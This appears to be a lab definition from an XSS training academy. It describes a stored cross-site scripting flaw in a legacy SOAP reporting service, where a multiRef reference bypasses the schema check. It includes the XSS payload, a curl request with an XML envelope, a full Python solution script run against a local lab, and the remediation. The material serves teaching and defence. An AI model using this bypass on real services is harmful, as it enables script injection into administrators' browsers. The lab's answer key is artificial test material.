@@ -1,0 +1,294 @@
+id: soap-reporting-multiref
+order: 66
+title: SOAP-encoded multi-refs past the schema check
+category: soap-api
+technique: filter-bypass
+api: soap
+api_entry:
+  type: SOAP API
+  endpoint: /soap/ReportingService
+  docs: /soap/ReportingService?wsdl
+difficulty: very-hard
+summary: An old SOAP 1.1 service schedules e-mail reports of the BI exports; administrators see every schedule.
+description: |
+  **ReportingService** is a legacy SOAP 1.1 service that schedules e-mail reports of the BI exports. Any member can
+  schedule one; administrators review all schedules under **Administration › Report schedules**. The service
+  checks every parameter against the rules in its WSDL before anything is stored.
+
+  Make script run when **Dana Whitfield** opens **Report schedules** (`/admin/report-schedules`).
+application:
+  feature: Report schedules (Administration)
+  route: /admin/report-schedules
+  method: POST /soap/ReportingService ScheduleReport (rpc/encoded) → GET /admin/report-schedules
+vulnerable_input:
+  source: SOAP 1.1 rpc/encoded body of ReportingService ScheduleReport
+  name: name, sent by reference (href="#id") to a multiRef
+output_context: HTML element content (server-rendered admin table cell)
+sink: admin/report-schedules.ejs — <strong><%- s.nameHtml %></strong> from scheduleNameHtml() in src/routes/report-schedules.js
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-1287
+    name: Improper Validation of Specified Type of Input
+  - id: CWE-436
+    name: Interpretation Conflict
+learning_objectives:
+- Read an rpc/encoded WSDL and the SOAP 1.1 section 5 encoding it names.
+- Move a value out of the element a validator reads with href/id multi-references.
+- Recognise a check that runs on a different form of the data than the one stored.
+prerequisites:
+- Completed "Namespace confusion between the XML sanitizer and the page".
+- Completed "Double decoding after validation in discussion highlights".
+accounts:
+  attacker: alex.rivera
+  victim: dana.whitfield
+completion:
+  condition: An alert() dialog opens while Dana views Administration › Report schedules.
+  marker: dialog
+  delivery: stored
+  victim: dana.whitfield
+  route_pattern: ^/admin/report-schedules$
+  victim_steps:
+  - login: victim
+  - goto: /admin/report-schedules
+  - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset soap-reporting-multiref). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "soap-reporting-multiref", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/soap/reporting.js
+  - services/app/src/routes/report-schedules.js
+  region: lab:soap-reporting-multiref
+  vulnerable: The parameter check reads the text of each parameter element and skips parameters that carry an href; the SOAP-encoding decoder then resolves the reference to the multiRef value, which is stored unchecked. The admin page prints the name as stored.
+  secure: References are resolved first and the resolved values are checked; the admin page HTML-encodes the name.
+  secure_reference: services/app/src/soap/reporting.js and services/app/src/routes/report-schedules.js (#region lab:soap-reporting-multiref, secure branches)
+  data_flow:
+  - 'Source: <name href="#n1"/> in ScheduleReport and <multiRef id="n1">&lt;img …&gt;</multiRef> beside it in the Body'
+  - 'Filter: checkValues() on the literal text of the operation element — name is skipped because it has an href'
+  - 'Decoding: resolved() follows href="#n1" to the multiRef text <img …>'
+  - 'Storage: report_schedules.name'
+  - 'Sink: /admin/report-schedules prints the name raw'
+  root_cause: |
+    Validation was written for document/literal messages and runs before the SOAP encoding is decoded. In rpc/encoded
+    messages a parameter can be a reference, so the value checked and the value used are different nodes.
+  remediation: |
+    Decode the message completely (resolve every multi-reference) before validating, and validate the values that will
+    be stored. Disable SOAP encoding if no client needs it. Encode at output.
+hints:
+- 'Read the binding in the WSDL: style and use. What does use="encoded" allow that a literal body does not?'
+- 'SOAP 1.1 section 5: a parameter can point somewhere else in the Body.'
+- Which of the two places does the parameter check read?
+solution:
+  payload: <name href="#n1"/> … <multiRef id="n1">&lt;img src=x onerror=alert(document.domain)&gt;</multiRef>
+  walkthrough: |
+    1. Read `/soap/ReportingService?wsdl`: `style="rpc"`, `use="encoded"` with the SOAP 1.1 encoding
+       (`http://schemas.xmlsoap.org/soap/encoding/`). `ScheduleReport` takes `name`, `recipients` and `cron`.
+    2. A name with markup (`&lt;img …&gt;`) → fault `name must be plain text of 1 to 80 characters`.
+    3. SOAP encoding lets a parameter refer to a value elsewhere in the Body: `<name href="#n1"/>` and a
+       `multiRef` element with `id="n1"`. The check reads the parameter element; the decoder resolves the reference
+       afterwards:
+       ```
+       curl -s http://localhost:8280/soap/ReportingService -H 'Content-Type: text/xml; charset=utf-8' -H 'SOAPAction: "urn:halcyon-logistics:reporting:v1/ScheduleReport"' --data-binary @schedule.xml
+       ```
+       ```xml
+       <?xml version="1.0" encoding="utf-8"?>
+       <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+         <soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>alex.rivera</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+         <soap:Body soap:encodingStyle="http://schemas.xmlsoap.org/soap/encoding/">
+       <r:ScheduleReport xmlns:r="urn:halcyon-logistics:reporting:v1"><name href="#n1"/><recipients>ops@halcyon-logistics.test</recipients><cron>0 7 * * 1</cron></r:ScheduleReport>
+       <multiRef id="n1" xmlns:soapenc="http://schemas.xmlsoap.org/soap/encoding/" soapenc:root="0">&lt;img src=x onerror=alert(document.domain)&gt;</multiRef>
+         </soap:Body>
+       </soap:Envelope>
+       ```
+       → `200` with a `scheduleId`.
+    4. Dana opens **Administration › Report schedules**: the name is an image whose `onerror` runs. Run the victim
+       simulation.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """SOAP-encoded multi-refs past the schema check: solution script.
+
+    ReportingService is a SOAP 1.1 rpc/encoded service. Its parameter check reads the values in the operation
+    element; a parameter sent by reference (href="#id") is resolved later from a multiRef element, unchecked."""
+    LAB = 'soap-reporting-multiref'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    import html
+
+    WSSE = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd'
+    PASSWORD_TEXT = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText'
+    ENV = {'1.1': 'http://schemas.xmlsoap.org/soap/envelope/', '1.2': 'http://www.w3.org/2003/05/soap-envelope'}
+
+
+    def envelope(body, version='1.1', user='alex.rivera', encoding='utf-8', body_attrs=''):
+        """A SOAP envelope signed in with a WS-Security UsernameToken (account name and password)."""
+        return (f'<?xml version="1.0" encoding="{encoding}"?>\n'
+                f'<soap:Envelope xmlns:soap="{ENV[version]}">\n'
+                f'  <soap:Header><wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                f'<wsse:Password Type="{PASSWORD_TEXT}">{PASSWORD}</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>\n'
+                f'  <soap:Body{body_attrs}>\n{body}\n  </soap:Body>\n</soap:Envelope>\n')
+
+
+    def soap_headers(action, version='1.1', charset='utf-8'):
+        if version == '1.1':
+            return {'Content-Type': f'text/xml; charset={charset}', 'SOAPAction': f'"{action}"'}
+        return {'Content-Type': f'application/soap+xml; charset={charset}; action="{action}"'}
+
+
+    def soap(session, path, action, body, version='1.1', **kw):
+        """POST one SOAP request; returns (HTTP status, answer text)."""
+        status, _, text, _ = session.send('POST', path, envelope(body, version, **kw), soap_headers(action, version))
+        return status, text
+
+
+    def field(text, name):
+        """The text of the first <name> element in a SOAP answer (or the fault string)."""
+        m = re.search(rf'<(?:[\w.-]+:)?{name}\b[^>]*>([^<]*)</', text)
+        return html.unescape(m.group(1)) if m else None
+
+
+    def fault(text):
+        return field(text, 'faultstring') or field(text, 'Text') or text[:200]
+
+    NS = 'urn:halcyon-logistics:reporting:v1'
+    ACTION = f'{NS}/ScheduleReport'
+    ENC = 'http://schemas.xmlsoap.org/soap/encoding/'
+    NAME = '&lt;img src=x onerror=alert(document.domain)&gt;'
+
+
+    def schedule(name_xml, extra=''):
+        return (f'<r:ScheduleReport xmlns:r="{NS}">{name_xml}<recipients>ops@halcyon-logistics.test</recipients>'
+                f'<cron>0 7 * * 1</cron></r:ScheduleReport>{extra}')
+
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. The WSDL is rpc/encoded (SOAP section 5). A name with markup is refused by the parameter check.')
+    status, text = soap(alex, '/soap/ReportingService', ACTION, schedule(f'<name>{NAME}</name>'))
+    print('  ', status, fault(text))
+
+    step('2. Send name by reference: <name href="#n1"/> and the value in a multiRef next to the operation.')
+    multiref = f'<multiRef id="n1" xmlns:soapenc="{ENC}" soapenc:root="0">{NAME}</multiRef>'
+    status, text = soap(alex, '/soap/ReportingService', ACTION, schedule('<name href="#n1"/>', multiref),
+                        body_attrs=f' soap:encodingStyle="{ENC}"')
+    print('  ', status, 'scheduleId', field(text, 'scheduleId'))
+
+    step('3. Dana opens Administration > Report schedules.')
+    hits = run_victim()
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /developers/console
+  - select:
+      selector: '#console-method'
+      value: POST
+  - fill:
+      selector: '#console-url'
+      value: /soap/ReportingService
+  - fill:
+      selector: '#console-headers'
+      value: |-
+        Content-Type: text/xml; charset=utf-8
+        SOAPAction: "urn:halcyon-logistics:reporting:v1/ScheduleReport"
+  - fill:
+      selector: '#console-body'
+      value: |-
+        <?xml version="1.0" encoding="utf-8"?>
+        <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+          <soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>alex.rivera</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+          <soap:Body soap:encodingStyle="http://schemas.xmlsoap.org/soap/encoding/">
+        <r:ScheduleReport xmlns:r="urn:halcyon-logistics:reporting:v1"><name href="#n1"/><recipients>ops@halcyon-logistics.test</recipients><cron>0 7 * * 1</cron></r:ScheduleReport>
+        <multiRef id="n1" xmlns:soapenc="http://schemas.xmlsoap.org/soap/encoding/" soapenc:root="0">&lt;img src=x onerror=alert(document.domain)&gt;</multiRef>
+          </soap:Body>
+        </soap:Envelope>
+  - click: '#console-send'
+  - waitFor: '#console-response[data-done="1"]'
